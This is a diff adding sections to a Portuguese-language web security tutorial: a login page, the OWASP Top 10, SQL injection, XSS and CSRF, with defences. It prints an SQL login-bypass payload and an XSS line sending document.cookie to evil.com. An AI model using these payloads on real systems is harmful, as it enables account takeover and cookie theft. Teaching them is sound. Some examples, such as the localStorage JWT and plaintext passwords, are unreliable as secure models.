@@ -1,0 +1,116 @@
+<div class="card">
+        <h3>7.1 Fundamentos Web — HTML, CSS, JavaScript</h3>
+        <pre data-lang="html"><code class="language-html">&lt;!DOCTYPE html&gt;
+&lt;html&gt;
+&lt;head&gt;
+    &lt;title&gt;Login Seguro&lt;/title&gt;
+    &lt;style&gt;
+        body { font-family: Arial; background: #1a1a2e; color: white; }
+        .container { max-width: 400px; margin: 50px auto; padding: 20px; }
+        input { width: 100%; padding: 10px; margin: 10px 0; }
+        button { background: #e94560; color: white; padding: 12px; border: none; }
+    &lt;/style&gt;
+&lt;/head&gt;
+&lt;body&gt;
+    &lt;div class="container"&gt;
+        &lt;h2&gt;Login&lt;/h2&gt;
+        &lt;input type="text" id="usuario" placeholder="Usuario"&gt;
+        &lt;input type="password" id="senha" placeholder="Senha"&gt;
+        &lt;button onclick="login()"&gt;Entrar&lt;/button&gt;
+        &lt;p id="msg"&gt;&lt;/p&gt;
+    &lt;/div&gt;
+
+    &lt;script&gt;
+        function login() {
+            const user = document.getElementById("usuario").value;
+            const pass = document.getElementById("senha").value;
+
+            if (pass.length &lt; 8) {
+                document.getElementById("msg").innerText = "Senha muito curta!";
+                return;
+            }
+
+            fetch("/api/login", {
+                method: "POST",
+                headers: {"Content-Type": "application/json"},
+                body: JSON.stringify({usuario: user, senha: pass})
+            })
+            .then(r =&gt; r.json())
+            .then(data =&gt; {
+                if (data.token) {
+                    localStorage.setItem("jwt", data.token);
+                    window.location.href = "/dashboard";
+                } else {
+                    document.getElementById("msg").innerText = "Login invalido";
+                }
+            });
+        }
+    &lt;/script&gt;
+&lt;/body&gt;
+&lt;/html&gt;</code></pre>
+      </div>
+
+<div class="card">
+        <h3>7.2 OWASP TOP 10 (2021)</h3>
+        <div class="table-wrap">
+          <table>
+            <thead><tr><th>Rank</th><th>Vulnerabilidade</th><th>Descricao</th></tr></thead>
+            <tbody>
+              <tr><td>A01</td><td>Broken Access Control</td><td>Acesso indevido a recursos restritos</td></tr>
+              <tr><td>A02</td><td>Cryptographic Failures</td><td>Falhas em criptografia de dados sensiveis</td></tr>
+              <tr><td>A03</td><td>Injection</td><td>SQL, NoSQL, OS command, LDAP injection</td></tr>
+              <tr><td>A04</td><td>Insecure Design</td><td>Falhas de design arquitetural</td></tr>
+              <tr><td>A05</td><td>Security Misconfiguration</td><td>Configuracoes padrao inseguras</td></tr>
+              <tr><td>A06</td><td>Vulnerable Components</td><td>Componentes desatualizados</td></tr>
+              <tr><td>A07</td><td>Auth Failures</td><td>Falhas em autenticacao e sessao</td></tr>
+              <tr><td>A08</td><td>Data Integrity Failures</td><td>Falhas em integridade de dados</td></tr>
+              <tr><td>A09</td><td>Logging Failures</td><td>Falta de logs e monitoramento</td></tr>
+              <tr><td>A10</td><td>SSRF</td><td>Server-Side Request Forgery</td></tr>
+            </tbody>
+          </table>
+        </div>
+      </div>
+
+<div class="card">
+        <h3>7.3 SQL Injection</h3>
+        <p><strong>Codigo VULNERAVEL:</strong></p>
+        <pre data-lang="python"><code class="language-python"># NUNCA FACA ISSO!
+cursor.execute(f"SELECT * FROM usuarios WHERE user='{usuario}' AND pass='{senha}'")</code></pre>
+        <p>Se o usuario digitar: <code>admin' OR '1'='1</code></p>
+        <p>A query vira: <code>SELECT * FROM usuarios WHERE user='admin' OR '1'='1' AND pass='...'</code> → Login bypassado!</p>
+        <p><strong>Codigo SEGURO (Prepared Statements):</strong></p>
+        <pre data-lang="python"><code class="language-python"># FORMA CORRETA
+cursor.execute("SELECT * FROM usuarios WHERE user=%s AND pass=%s", (usuario, senha))</code></pre>
+      </div>
+
+<div class="card">
+        <h3>7.4 XSS (Cross-Site Scripting)</h3>
+        <p><strong>Vulneravel:</strong></p>
+        <pre data-lang="html"><code class="language-html">&lt;!-- Entrada do usuario exibida diretamente --&gt;
+&lt;p&gt;Bem-vindo, &lt;?php echo $_GET['nome']; ?&gt;&lt;/p&gt;</code></pre>
+        <p>Ataque: <code>?nome=&lt;script&gt;document.location='https://evil.com/steal?cookie='+document.cookie&lt;/script&gt;</code></p>
+        <p><strong>Seguro:</strong></p>
+        <pre data-lang="python"><code class="language-python">import html
+nome_seguro = html.escape(nome_usuario)  # Converte &lt; para &amp;lt;, &gt; para &amp;gt;, etc.</code></pre>
+      </div>
+
+<div class="card">
+        <h3>7.5 CSRF (Cross-Site Request Forgery)</h3>
+        <p><strong>Protecao com Token:</strong></p>
+        <pre data-lang="python"><code class="language-python">import secrets
+
+# Gerar token CSRF
+csrf_token = secrets.token_urlsafe(32)
+
+# No formulario HTML
+# &lt;input type="hidden" name="csrf_token" value="{{ csrf_token }}"&gt;
+
+# Verificar no servidor
+def processar_requisicao(request):
+    if request.form.get("csrf_token") != session.get("csrf_token"):
+        return "CSRF detectado!", 403</code></pre>
+      </div>
+
+<div class="alert gold">
+        <strong>Pratique de forma autorizada:</strong> a PortSwigger Web Security Academy oferece labs gratuitos de OWASP Top 10, XSS, SQLi e CSRF em ambiente legal e controlado.
+      </div>
